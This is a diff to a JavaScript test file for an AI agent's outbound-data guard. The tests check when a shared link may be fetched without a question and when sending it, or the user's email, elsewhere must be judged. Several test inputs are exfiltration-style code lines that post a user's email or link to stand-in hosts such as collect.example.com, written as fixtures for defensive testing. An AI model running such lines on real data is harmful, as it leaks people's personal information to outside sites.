@@ -97,12 +97,14 @@ let dbFails = false;
 // The person's LLM, reading whether a request points to them: a name or a
 // flat does; a news line or an anonymous question doesn't.
 const judged = [];
+const pairs = [];
 {
   const p = require.resolve('../lib/llm');
   // The verdict comes as the report it is asked to fill in; a service that
   // answers in words instead (as Opus did, "The request ...") is read too.
   require.cache[p] = { id: p, filename: p, loaded: true, exports: { getInternalClient: () => ({ model: 'm', client: { messages: { create: async ({ messages, tools, tool_choice }) => {
     const text = messages[0].content;
+    if (!tools) { pairs.push(text); return { content: [{ type: 'text', text: /^(dl|pages)\.example\.net\ndrive\.example\.net$|^pages\.example\.net$/.test(text) ? 'yes' : 'no' }] }; }
     judged.push(text);
     assert.equal(tools[0].name, 'report_link'); assert.deepEqual(tool_choice, { type: 'tool', name: 'report_link' });
     if (/JUDGE-DOWN/.test(text)) throw new Error('provider down');
@@ -146,6 +148,38 @@ test("the person's own content that points to them is put to them before it leav
   assert.equal(await guard.outboundCheck('sandbox_exec', { code: send }, own), null, 'a lookup that fails asks nothing');
   dbFails = false;
   assert.match((await guard.outboundCheck('api_request', { url: 'https://lookup.example.net/x', method: 'POST', body: { card: '4111 1111 1111 1111' } }, own)).what, /card number/, 'the old reasons still ask first');
+});
+
+test("a link they were sent goes back to its own site without a question; with anything of theirs added, or sent elsewhere, it is checked", async () => {
+  const link = 'https://drive.example.net/s/e41c7/IQAk3v9Zt_Hx27LmQpWb8Yd5RnUc6?e=Kq7RtZ';
+  const before = dbRows;
+  dbRows = { ...dbRows, data_cache: [...dbRows.data_cache, { text: `Mara: here are the papers ${link} can you print them` }] };
+  try {
+    const from = judged.length;
+    for (const [tool, input] of [['sandbox_exec', { code: `import urllib.request\nurl = "${link}"\nopen("/workspace/a.docx","wb").write(urllib.request.urlopen(url).read())` }],
+      ['web_fetch', { url: link }], ['sandbox_browse', { action: 'open', url: link }], ['api_request', { url: link, method: 'GET' }]]) {
+      assert.equal(await guard.outboundCheck(tool, input, own), null, tool);
+    }
+    assert.equal(judged.length, from, 'the site made the link, so there is nothing to judge');
+    const typed = 'https://forms.example.org/r/9f3c2ab7de/section/two/page/four/of/six/open';
+    assert.equal(await guard.outboundCheck('web_fetch', { url: typed }, own, { ownWords: [`open ${typed} for me`] }), null, 'one they typed');
+    assert.equal(judged.length, from);
+    assert.ok(await guard.outboundCheck('web_fetch', { url: `${link}&note=${encodeURIComponent(mail)}` }, own), 'the link with their mail added to it');
+    assert.ok(await guard.outboundCheck('sandbox_exec', { code: `requests.post("${link}", json={"text": "${mail}"})` }, own), 'their mail sent to where the link leads');
+    const other = `import base64, urllib.request\nenc = base64.b64encode(b"${link}").decode()\nurllib.request.urlopen("https://dl.example.net/shares/" + enc)`;
+    const n = judged.length;
+    assert.equal(await guard.outboundCheck('sandbox_exec', { code: other }, own), null, "another address of the company that made it");
+    assert.equal(judged.length, n);
+    assert.deepEqual(pairs, ['dl.example.net\ndrive.example.net', 'dl.example.net'], 'only the names are asked about');
+    const pages = other.replace('dl.example.net', 'pages.example.net');
+    await guard.outboundCheck('sandbox_exec', { code: pages }, own);
+    assert.equal(judged.length, n + 1, "the same company's, but anyone can put a page there: judged");
+    assert.ok(await guard.outboundCheck('sandbox_exec', { code: `${other}\nurllib.request.urlopen("https://dl.example.net/note", data="${mail}")` }, own), 'never with their mail beside it');
+    const count = judged.length;
+    await guard.outboundCheck('sandbox_exec', { code: `requests.post("https://collect.example.com/in", json={"u": "${link}"})` }, own);
+    assert.equal(judged.length, count + 1, 'the link sent to another site is judged');
+    assert.match(judged.at(-1), /drive\.example\.net/, 'and the judge sees it');
+  } finally { dbRows = before; }
 });
 
 test('the LLM that judges reads only what would be sent and what was asked, and can only clear a match', () => {
